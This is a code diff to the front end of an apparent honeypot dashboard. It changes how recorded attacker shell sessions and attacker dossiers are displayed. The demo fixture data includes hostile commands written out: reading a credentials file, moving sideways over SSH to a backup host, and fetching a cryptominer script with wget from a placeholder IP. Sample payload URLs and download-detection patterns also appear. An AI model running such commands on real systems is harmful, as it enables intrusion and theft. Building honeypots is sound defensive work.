@@ -995,7 +995,9 @@ const onEvent=(e,count)=>{
 };
 
 /* ---------- replay shell ---------- */
-const DEMO_REPLAY=[{cmd:'uname -a',out:'Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/invoices',out:'2024_Q1.zip  2024_Q2.zip  vip_clients.xlsx  bank_credentials.txt'},{cmd:'ps aux',out:'USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot           1  0.0  0.0 169456 13240 ?        Ss   Nov02   0:12 /sbin/init\nroot         412  0.0  0.0  72344  6100 ?        Ss   Nov02   0:03 /usr/sbin/sshd -D\nroot         558  0.2  0.9 4023124 61720 ?      Ssl  Nov02  11:40 /usr/bin/dockerd\nroot         601  0.1  0.6 2210312 42988 ?      Ssl  Nov02   7:12 /usr/bin/containerd\nroot         890  0.0  0.0  18104  3420 ?        Ss   Nov02   0:01 /usr/sbin/cron -f\nroot        1034  0.0  0.3  98652 24744 ?        Ssl  Nov02   0:44 /usr/lib/postgresql/15/bin/postgres\nroot        1201  0.4  1.2 1888300 81230 ?      Ssl  Nov02  19:02 /usr/bin/qdrant\nroot        1440  0.0  0.0  44716  5210 ?        Ss   Nov02   0:00 /usr/sbin/nginx -g daemon off;\nroot        1502  0.0  0.1  88220 11840 ?        Sl   Nov02   0:11 nvidia-persistenced --persistence-mode\nollama      2088  0.6  3.4 7102112 229984 ?     Ssl  Nov02  42:17 /usr/local/bin/ollama serve\nroot        3355  0.0  0.0  21412  4372 ?        Ss   08:14   0:00 sshd: admin [priv]\nadmin       3411  0.0  0.0  22640  5512 ?        S    08:14   0:00 sshd: admin@pts/2\nadmin       3412  0.0  0.0  10212  4988 pts/2    Ss   08:14   0:00 -bash\nroot        3990  0.0  0.0  21412  4336 ?        Ss   09:41   0:00 sshd: unknown [priv]\nroot        3991  0.0  0.0   8256  1244 ?        S    09:41   0:00 sshd: [net]'},{cmd:'cat /srv/invoices/bank_credentials.txt',out:'office home banking - user: accounting  pass: Spr1ngtime!2024'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
+// where a command was typed: the first fake server, or user@host on the second
+const promptOf=h=>h?h+(h.startsWith('root@')?':~# ':':~$ '):'root@backup-office:~# ';
+const DEMO_REPLAY=[{cmd:'uname -a',out:'Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/invoices',out:'2024_Q1.zip  2024_Q2.zip  vip_clients.xlsx  bank_credentials.txt'},{cmd:'ps aux',out:'USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot           1  0.0  0.0 169456 13240 ?        Ss   Nov02   0:12 /sbin/init\nroot         412  0.0  0.0  72344  6100 ?        Ss   Nov02   0:03 /usr/sbin/sshd -D\nroot         558  0.2  0.9 4023124 61720 ?      Ssl  Nov02  11:40 /usr/bin/dockerd\nroot         601  0.1  0.6 2210312 42988 ?      Ssl  Nov02   7:12 /usr/bin/containerd\nroot         890  0.0  0.0  18104  3420 ?        Ss   Nov02   0:01 /usr/sbin/cron -f\nroot        1034  0.0  0.3  98652 24744 ?        Ssl  Nov02   0:44 /usr/lib/postgresql/15/bin/postgres\nroot        1201  0.4  1.2 1888300 81230 ?      Ssl  Nov02  19:02 /usr/bin/qdrant\nroot        1440  0.0  0.0  44716  5210 ?        Ss   Nov02   0:00 /usr/sbin/nginx -g daemon off;\nroot        1502  0.0  0.1  88220 11840 ?        Sl   Nov02   0:11 nvidia-persistenced --persistence-mode\nollama      2088  0.6  3.4 7102112 229984 ?     Ssl  Nov02  42:17 /usr/local/bin/ollama serve\nroot        3355  0.0  0.0  21412  4372 ?        Ss   08:14   0:00 sshd: admin [priv]\nadmin       3411  0.0  0.0  22640  5512 ?        S    08:14   0:00 sshd: admin@pts/2\nadmin       3412  0.0  0.0  10212  4988 pts/2    Ss   08:14   0:00 -bash\nroot        3990  0.0  0.0  21412  4336 ?        Ss   09:41   0:00 sshd: unknown [priv]\nroot        3991  0.0  0.0   8256  1244 ?        S    09:41   0:00 sshd: [net]'},{cmd:'cat /srv/invoices/bank_credentials.txt',out:'office home banking - user: accounting  pass: Spr1ngtime!2024'},{cmd:'ssh backup@10.20.0.12',out:'Last login: Tue Dec 22 03:00:02 2026 from 10.20.4.15'},{host:'backup@nas-01',cmd:'ls /backup/keys',out:'README.txt  offline-2025.gpg  offline-2026.gpg  vault-01.pub'},{host:'backup@nas-01',cmd:'exit',out:'logout\nConnection to 10.20.0.12 closed.'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
 let replay=DEMO_REPLAY,replayIp='',gen=0;
 const term=$('term');
 // new lines keep the shell at the bottom, unless the reader scrolled up to read
@@ -1007,13 +1009,13 @@ const play=async()=>{
   const my=++gen;
   if(!replay.length){term.textContent='';term.append(span('p','root@backup-office:~# '),span('cur','█'));return}
   if(STILL){ // reduced motion: the last session appears already written
-    term.textContent='';replay.forEach((c,i)=>{term.append(span('p','root@backup-office:~# '),span('c',c.cmd+'\n'),outNode('r:'+i,c.out,c.trunc))});
+    term.textContent='';replay.forEach((c,i)=>{term.append(span('p',promptOf(c.host)),span('c',c.cmd+'\n'),outNode('r:'+i,c.out,c.trunc))});
     term.scrollTop=term.scrollHeight;return}
   for(;;){
     term.innerHTML='';term._follow=true;
     for(const [i,c] of replay.entries()){
       const p=outParts(c.out);
-      for(const [k,t,sp] of [['p','root@backup-office:~# ',0],['c',c.cmd+'\n',60],['o',p.head,6]]){
+      for(const [k,t,sp] of [['p',promptOf(c.host),0],['c',c.cmd+'\n',60],['o',p.head,6]]){
         const s=document.createElement('span');s.className=k;term.append(s);
         if(!sp)s.textContent=t;else for(const ch of t){if(my!==gen)return;s.textContent+=ch;if(ch==='\n')toEnd();await wait(sp)}
         toEnd();
@@ -1096,10 +1098,10 @@ const drawLive=()=>{
   }
   drawHead();
   const cur=LIVES.find(x=>x.id===SEL);term.textContent='';
-  const PR=cur.proto==='telnet'?'router# ':'root@backup-office:~# ';
+  const PR=h=>cur.proto==='telnet'?'router# ':promptOf(h);
   if(cur.total&&cur.total>cur.cmds.length)term.append(span('ocut',`(${cur.total-cur.cmds.length} earlier commands not kept)\n`));
-  cur.cmds.forEach((c,i)=>{term.append(span('p',PR),span('c',c.cmd+'\n'),outNode(SEL+':'+i,c.out,c.trunc))});
-  if(!cur.oneOff)term.append(span('p',PR),span('cur','█'));
+  cur.cmds.forEach((c,i)=>{term.append(span('p',PR(c.host)),span('c',c.cmd+'\n'),outNode(SEL+':'+i,c.out,c.trunc))});
+  if(!cur.oneOff)term.append(span('p',PR(cur.at)),span('cur','█'));
   toEnd();
 };
 // someone new in the fake shell: the panel flashes once and the tab title says LIVE.
@@ -1140,7 +1142,7 @@ Object.assign(IC,{paranoid:IC.not_today,keyring:IC.key_keeper,ai_hunters:IC.expl
   atlas:IC.globetrotter,glacier:IC.wall_of_ice,permafrost:IC.wall_of_ice,storyteller:IC.chatterbox,time_thief:IC.stolen_time,
   iron_will:IC.week_streak,graveyard:IC.night_shift,minotaur:IC.hourglass,poacher:IC.bait,ghost_shell:IC.chatterbox,
   eternal_sleep:IC.night_shift,bestiary_master:IC.first_blood,slow_mirror:IC.hourglass,buffering:IC.hourglass,lost_archive:IC.explorer,
-  patience:IC.stolen_time,sisyphus:IC.stolen_time});
+  patience:IC.stolen_time,sisyphus:IC.stolen_time,second_floor:IC.explorer,locked_out:IC.lock});
 const TRAPS={tarpit:['Tarpit','var(--yellow)'],ssh:['AI shell (SSH)','var(--violet)'],telnet:['Fake router (Telnet)','var(--accent)']};
 const SRC=[['tarpit','Minutes in the tarpit','1 XP/min','var(--yellow)'],['shell','AI shell commands','5 XP','var(--violet)'],['bans','Bans','25 XP','var(--red)'],
   ['countries','New countries','40 XP','var(--accent)'],['lures','Decoys','per bait','var(--pink)'],['streak','Streak bonus','daily','var(--dim)'],['bonus','Achievements and challenges','','var(--green)']];
@@ -1683,6 +1685,7 @@ const demoDossier=ip=>{
   const cats=[...new Set([...(base.logins?['Brute-Force','SSH']:base.tarpitSec?['Port Scan','SSH']:[]),...cat])];
   return {...base,speciesId:sid,traps:base.tarpitSec?3:0,timeline:tl.reverse(),commands:base.sample||[],hosts:(base.sample||[]).some(x=>/\[link\]/.test(x))?['[link]']:[],images:[],tags:[base.species],
     keys:/authorized_keys/.test(base.sample||[])?['ssh-ed25519 SHA256:Demo7FakeKeyFingerprintDoNotUse']:[],
+    fwAllowed:sid==='hijacker'?['203.0.113.60','198.51.100.23']:[],
     setpw:/passwd|chpasswd/.test(base.sample||[])?['root=koJ9…','superset=Tr9x…']:[],markers:/echo/.test(base.sample||[])?['__RP_A__','___GSCAN_END___']:[],payloads:(base.sample||[]).some(x=>/wget|curl/.test(x))?['/tmp/amd64','.i1']:[],
     samples:(base.sample||[]).some(x=>/wget|curl/.test(x))?[{path:'/var/.c/.s/.u',size:5120,sha256:'9f2c4e1ad0b7c3e85a61f04d2b9e7c13a58d06f4e2b1c9a7d3e5f08b6c4a2d91'}]:[],
     urls:(base.sample||[]).some(x=>/wget|curl/.test(x))?['http://185.220.101.4/b/amd64','http://45.95.147.200/static/install.sh']:[],emails:sid==='ransom'?['unlock@protonmail.example']:[],
@@ -1693,9 +1696,10 @@ const demoDossier=ip=>{
 const reportText=d=>[`ATLAS//ICE dossier · ${d.name}`,`IP: ${d.ip} · ${d.country||'Unknown'}${d.regcc?` (registered in ${d.regcc})`:''}`,`Species: ${d.species} (${d.rarity})`,`First seen: ${d.first} · last seen: ${d.last}`,
   d.seenOnly?'Never touched a trap: seen only in the feed.':`Tarpit: ${d.tarpitSec?dur(d.tarpitSec):'–'} · logins: ${d.logins} · commands: ${d.cmds}`,d.family?`Family: ${d.family.name} (${d.family.size} attackers)`:'',
   (d.passwords||[]).length?`Credentials tried:\n  ${d.passwords.join('\n  ')}`:'',
-  (d.transcript||[]).length?`Transcript:\n${d.transcript.map(c=>`$ ${c.cmd}\n${c.out||''}${c.trunc?'[output cut — rest not kept]':''}`).join('\n')}`:((d.commands||[]).length?`Commands:\n  ${d.commands.join('\n  ')}`:''),
+  (d.transcript||[]).length?`Transcript:\n${d.transcript.map(c=>`${c.host||''}$ ${c.cmd}\n${c.out||''}${c.trunc?'[output cut — rest not kept]':''}`).join('\n')}`:((d.commands||[]).length?`Commands:\n  ${d.commands.join('\n  ')}`:''),
   (d.hosts||[]).length?`Download hosts: ${d.hosts.join(', ')}`:'',
   (d.keys||[]).length?`SSH keys planted:\n  ${d.keys.join('\n  ')}`:'',
+  (d.fwAllowed||[]).length?`Authorized in the fake firewall: ${d.fwAllowed.join(', ')}`:'',
   (d.downloaders||[]).length?`Renamed downloaders:\n  ${d.downloaders.join('\n  ')}`:'',
   (d.setpw||[]).length?`Passwords it set (masked): ${d.setpw.join(', ')}`:'',
   (d.markers||[]).length?`Script markers: ${d.markers.join(', ')}`:'',
@@ -1725,6 +1729,7 @@ const drawDossier=d=>{
       <section${d.seenOnly?' hidden':''}><h4>What it typed</h4><pre class="dterm" id="dosTerm">${(d.passwords||[]).map(p=>`<span class="pw">login ${esc(p)}</span>`).join('\n')}${(d.passwords||[]).length&&(d.commands||[]).length?'\n':''}${(d.commands||[]).map(c=>'$ '+esc(c)).join('\n')||((d.passwords||[]).length?'':d.tarpitSec?'(nothing: it stayed stuck in the tarpit)':'(nothing: it never reached the fake shell)')}</pre>
       ${(d.hosts||[]).length||(d.images||[]).length?`<h4 style="margin-top:10px">Downloads from</h4><div class="tchips">${[...(d.hosts||[]),...(d.images||[]).map(i=>'image '+i)].map(h=>`<span class="tchip">${esc(h)}</span>`).join('')}</div>`:''}
       ${(d.keys||[]).length?`<h4 style="margin-top:10px">SSH keys it planted</h4><div class="tchips">${d.keys.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
+      ${(d.fwAllowed||[]).length?`<h4 style="margin-top:10px">Authorized in the fake firewall</h4><div class="tchips">${d.fwAllowed.map(p=>`<button type="button" class="tchip" data-ip="${esc(p)}">${esc(p)}</button>`).join('')}</div>`:''}
       ${(d.downloaders||[]).length?`<h4 style="margin-top:10px">Renamed downloaders</h4><div class="tchips">${d.downloaders.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${(d.setpw||[]).length?`<h4 style="margin-top:10px">Passwords it set</h4><div class="tchips">${d.setpw.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${(d.markers||[]).length?`<h4 style="margin-top:10px">Script markers</h4><div class="tchips">${d.markers.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
